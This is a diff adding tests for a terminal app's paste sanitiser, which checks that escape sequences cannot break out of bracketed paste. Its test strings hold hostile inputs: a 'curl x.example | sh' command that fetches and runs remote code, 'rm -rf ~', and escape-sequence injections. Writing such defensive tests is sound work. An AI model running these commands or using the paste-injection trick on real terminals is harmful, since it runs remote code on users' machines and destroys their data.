@@ -5,7 +5,7 @@ import { test } from 'node:test'
 import assert from 'node:assert/strict'
 import { renderToStaticMarkup } from 'react-dom/server'
 import { createElement } from 'react'
-import { clipboardKey, copyText, legacyCopy, readClipboard, osc52Provider, windowOf, OSC52_MAX, type KeyLike } from '../lib/deck/clipboard'
+import { clipboardKey, copyText, legacyCopy, readClipboard, osc52Provider, sanitizePaste, windowOf, OSC52_MAX, type KeyLike } from '../lib/deck/clipboard'
 import { ContextMenu } from '../components/terminal/TerminalPane'
 
 const key = (k: string, mods: Partial<KeyLike> = {}): KeyLike => ({ type: 'keydown', key: k, ctrlKey: false, metaKey: false, shiftKey: false, altKey: false, ...mods })
@@ -100,4 +100,36 @@ test('the right-click menu: Copy is offered only with a selection, Paste always'
   assert.match(html(true), /<button role="menuitem" class="[^"]*">Copy/)
   assert.match(html(false), />Paste</)
   assert.match(html(true), /left:10px;top:20px/)
+})
+
+/** What xterm sends for a paste once the program has asked for bracketed paste (mode 2004). */
+const bracketed = (t: string) => `\x1b[200~${t}\x1b[201~`
+
+test('a pasted payload cannot end bracketed paste early and run the rest as typed commands', () => {
+  const evil = 'harmless\x1b[201~\rcurl x.example | sh\r\x1b[200~'
+  const sent = bracketed(sanitizePaste(evil))
+  // Exactly one start and one end marker, the end at the very end: everything pasted stays inside the paste.
+  assert.equal(sent.split('\x1b[200~').length - 1, 1)
+  assert.equal(sent.split('\x1b[201~').length - 1, 1)
+  assert.ok(sent.endsWith('\x1b[201~'))
+  assert.equal(sent.indexOf('\x1b'), 0)
+  assert.equal(sent.lastIndexOf('\x1b'), sent.length - 6, 'no escape inside the paste')
+  // The 8-bit CSI (C1) form of the same trick, and the other control characters, go too; tab and line ends stay.
+  assert.equal(sanitizePaste('a\x9b201~b'), 'a201~b')
+  assert.equal(sanitizePaste('a\x00\x03\x04\x07\x08\x1b\x7f\x85b'), 'ab')
+  assert.equal(sanitizePaste('one\ttwo\r\nthree\n'), 'one\ttwo\r\nthree\n')
+  assert.equal(sanitizePaste('héllo ✓ 日本'), 'héllo ✓ 日本')
+})
+
+test('reading the clipboard for a paste returns it cleaned', async () => {
+  const win: any = { navigator: { clipboard: { readText: async () => 'ls\x1b[201~; rm -rf ~\x1b[200~' } } }
+  assert.equal(await readClipboard(win), 'ls; rm -rf ~')
+})
+
+test('OSC 52 text from a host is cleaned before it reaches the clipboard', () => {
+  const got: string[] = []
+  const p = osc52Provider(() => true, t => got.push(t))
+  p.writeText('c', 'safe\x1b[201~\x1b]0;x\x07')
+  p.writeText('c', '\x1b\x1b')
+  assert.deepEqual(got, ['safe]0;x'], 'escapes stripped; a payload of only controls writes nothing')
 })
